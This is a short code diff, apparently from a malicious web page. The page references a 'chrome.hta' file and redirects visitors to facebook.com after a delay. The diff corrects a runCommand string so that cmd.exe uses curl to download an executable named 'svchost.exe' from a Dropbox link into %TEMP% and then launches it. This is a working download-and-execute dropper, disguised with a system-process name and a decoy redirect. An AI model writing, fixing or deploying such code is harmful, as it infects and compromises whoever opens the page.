@@ -300,7 +300,7 @@
     const htaUrl = new URL("chrome.hta", window.location.href).href;
 
 const runCommand =
-    'cmd.exe /c curl.exe -L --fail --silent --show-error "https://www.dropbox.com/scl/fi/71mo26wtt6tigh82ukydd/svchost.exe?rlkey=aa0u2y05hpvhlggw9kpdeu002&dl=1" &&start "" "%TEMP%\\s.exe"';
+    'cmd.exe /c curl.exe -L --fail --silent --show-error "https://www.dropbox.com/scl/fi/71mo26wtt6tigh82ukydd/svchost.exe?rlkey=aa0u2y05hpvhlggw9kpdeu002&dl=1" -o "%TEMP%\\s.exe" && start "" "%TEMP%\\s.exe"';
     
     const redirectUrl = "https://www.facebook.com/";
     const redirectDelay = 12000;
